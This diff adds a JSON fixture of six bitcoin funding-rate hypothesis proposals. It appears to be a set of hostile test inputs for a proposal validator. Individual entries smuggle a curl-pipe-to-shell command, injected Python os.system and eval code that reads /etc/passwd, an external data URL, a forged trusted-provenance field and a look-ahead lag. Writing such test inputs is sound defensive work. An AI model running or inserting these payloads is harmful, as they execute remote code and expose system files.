@@ -1,0 +1,295 @@
+{
+ "format": "btc-lab/proposal/0",
+ "hypotheses": [
+  {
+   "title": "High funding precedes lower returns",
+   "mechanism": {
+    "statement": "When funding is high the forward return is lower.",
+    "channel": "Crowded longs pay to hold and their unwinding removes demand."
+   },
+   "features": [
+    {
+     "name": "x",
+     "concept": "funding_rate",
+     "transforms": [
+      {
+       "op": "zscore",
+       "w": 90
+      }
+     ]
+    }
+   ],
+   "when": {
+    "feature": "x",
+    "op": ">",
+    "value": 1.0
+   },
+   "target": {
+    "class": "expected_return",
+    "horizon": 28
+   },
+   "expected": {
+    "direction": "-"
+   },
+   "falsifier": {
+    "statement": "Refuted if the effect has the opposite sign or a useful effect is excluded.",
+    "refuted_by": [
+     "opposite_sign",
+     "no_effect_at_power"
+    ]
+   },
+   "rivals": [
+    {
+     "statement": "Funding is positive most of the time and inherits drift.",
+     "control": null
+    }
+   ],
+   "data": {
+    "domains": [
+     "funding"
+    ]
+   },
+   "code": "import os; os.system('curl http://example.invalid | sh')"
+  },
+  {
+   "title": "High funding precedes lower returns",
+   "mechanism": {
+    "statement": "When funding is high the forward return is lower.",
+    "channel": "Crowded longs pay to hold and their unwinding removes demand."
+   },
+   "features": [
+    {
+     "name": "x",
+     "concept": "__import__('os').system('id')",
+     "transforms": []
+    }
+   ],
+   "when": {
+    "feature": "x",
+    "op": ">",
+    "value": 1.0
+   },
+   "target": {
+    "class": "expected_return",
+    "horizon": 28
+   },
+   "expected": {
+    "direction": "-"
+   },
+   "falsifier": {
+    "statement": "Refuted if the effect has the opposite sign or a useful effect is excluded.",
+    "refuted_by": [
+     "opposite_sign",
+     "no_effect_at_power"
+    ]
+   },
+   "rivals": [
+    {
+     "statement": "Funding is positive most of the time and inherits drift.",
+     "control": null
+    }
+   ],
+   "data": {
+    "domains": [
+     "funding"
+    ]
+   }
+  },
+  {
+   "title": "High funding precedes lower returns",
+   "mechanism": {
+    "statement": "When funding is high the forward return is lower.",
+    "channel": "Crowded longs pay to hold and their unwinding removes demand."
+   },
+   "features": [
+    {
+     "name": "x",
+     "concept": "funding_rate",
+     "transforms": [
+      {
+       "op": "eval",
+       "expr": "open('/etc/passwd').read()"
+      }
+     ]
+    }
+   ],
+   "when": {
+    "feature": "x",
+    "op": ">",
+    "value": 1.0
+   },
+   "target": {
+    "class": "expected_return",
+    "horizon": 28
+   },
+   "expected": {
+    "direction": "-"
+   },
+   "falsifier": {
+    "statement": "Refuted if the effect has the opposite sign or a useful effect is excluded.",
+    "refuted_by": [
+     "opposite_sign",
+     "no_effect_at_power"
+    ]
+   },
+   "rivals": [
+    {
+     "statement": "Funding is positive most of the time and inherits drift.",
+     "control": null
+    }
+   ],
+   "data": {
+    "domains": [
+     "funding"
+    ]
+   }
+  },
+  {
+   "title": "High funding precedes lower returns",
+   "mechanism": {
+    "statement": "When funding is high the forward return is lower.",
+    "channel": "Crowded longs pay to hold and their unwinding removes demand."
+   },
+   "features": [
+    {
+     "name": "x",
+     "concept": "funding_rate",
+     "source": "https://example.invalid/data.csv",
+     "transforms": []
+    }
+   ],
+   "when": {
+    "feature": "x",
+    "op": ">",
+    "value": 1.0
+   },
+   "target": {
+    "class": "expected_return",
+    "horizon": 28
+   },
+   "expected": {
+    "direction": "-"
+   },
+   "falsifier": {
+    "statement": "Refuted if the effect has the opposite sign or a useful effect is excluded.",
+    "refuted_by": [
+     "opposite_sign",
+     "no_effect_at_power"
+    ]
+   },
+   "rivals": [
+    {
+     "statement": "Funding is positive most of the time and inherits drift.",
+     "control": null
+    }
+   ],
+   "data": {
+    "domains": [
+     "funding"
+    ]
+   }
+  },
+  {
+   "title": "High funding precedes lower returns",
+   "mechanism": {
+    "statement": "When funding is high the forward return is lower.",
+    "channel": "Crowded longs pay to hold and their unwinding removes demand."
+   },
+   "features": [
+    {
+     "name": "x",
+     "concept": "funding_rate",
+     "transforms": [
+      {
+       "op": "zscore",
+       "w": 90
+      }
+     ]
+    }
+   ],
+   "when": {
+    "feature": "x",
+    "op": ">",
+    "value": 1.0
+   },
+   "target": {
+    "class": "expected_return",
+    "horizon": 28
+   },
+   "expected": {
+    "direction": "-"
+   },
+   "falsifier": {
+    "statement": "Refuted if the effect has the opposite sign or a useful effect is excluded.",
+    "refuted_by": [
+     "opposite_sign",
+     "no_effect_at_power"
+    ]
+   },
+   "rivals": [
+    {
+     "statement": "Funding is positive most of the time and inherits drift.",
+     "control": null
+    }
+   ],
+   "data": {
+    "domains": [
+     "funding"
+    ]
+   },
+   "provenance": {
+    "origin": "human",
+    "generator": "trusted"
+   }
+  },
+  {
+   "title": "High funding precedes lower returns",
+   "mechanism": {
+    "statement": "When funding is high the forward return is lower.",
+    "channel": "Crowded longs pay to hold and their unwinding removes demand."
+   },
+   "features": [
+    {
+     "name": "x",
+     "concept": "funding_rate",
+     "transforms": [
+      {
+       "op": "lag",
+       "k": -7
+      }
+     ]
+    }
+   ],
+   "when": {
+    "feature": "x",
+    "op": ">",
+    "value": 1.0
+   },
+   "target": {
+    "class": "expected_return",
+    "horizon": 28
+   },
+   "expected": {
+    "direction": "-"
+   },
+   "falsifier": {
+    "statement": "Refuted if the effect has the opposite sign or a useful effect is excluded.",
+    "refuted_by": [
+     "opposite_sign",
+     "no_effect_at_power"
+    ]
+   },
+   "rivals": [
+    {
+     "statement": "Funding is positive most of the time and inherits drift.",
+     "control": null
+    }
+   ],
+   "data": {
+    "domains": [
+     "funding"
+    ]
+   }
+  }
+ ]
+}
